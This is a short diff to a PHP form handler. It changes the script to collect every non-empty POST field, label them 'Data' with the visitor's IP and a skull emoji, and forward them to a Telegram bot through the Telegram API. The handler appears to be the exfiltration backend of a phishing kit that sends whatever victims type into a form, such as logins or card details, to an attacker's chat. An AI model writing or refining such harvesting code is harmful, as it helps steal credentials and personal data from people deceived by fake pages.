@@ -8,7 +8,12 @@ include "../setting/functions.php";
 $botToken = $config['BOT_TOKEN'];
 $chatId = $config['CHAT_ID'];
 $ip = get_client_ip();
-$message = $_POST['message'] ?? '';
+$message = "";
+foreach ($_POST as $key => $value) {
+    if (!empty($value)) {
+        $message .= htmlspecialchars($key) . ": " . htmlspecialchars($value) . "\n";
+    }
+}
 
 // Get user IP address (handle proxies)
 function getUserIP() {
@@ -31,7 +36,7 @@ $sparkles = "\u{2728}";
 
 $emojiReady = "💀";
 
-$fullMessage = "<b>🌐 IP: {$userIP}</b> <code>" . htmlspecialchars($message) . "</code>\n\n" ;
+$fullMessage = "<b>{$emojiReady} IP: {$userIP}</b>\n{$rocket} <b>Data:</b>\n<code>{$message}</code> {$sparkles}";
 
 $url = "https://api.telegram.org/bot{$botToken}/sendMessage";
 
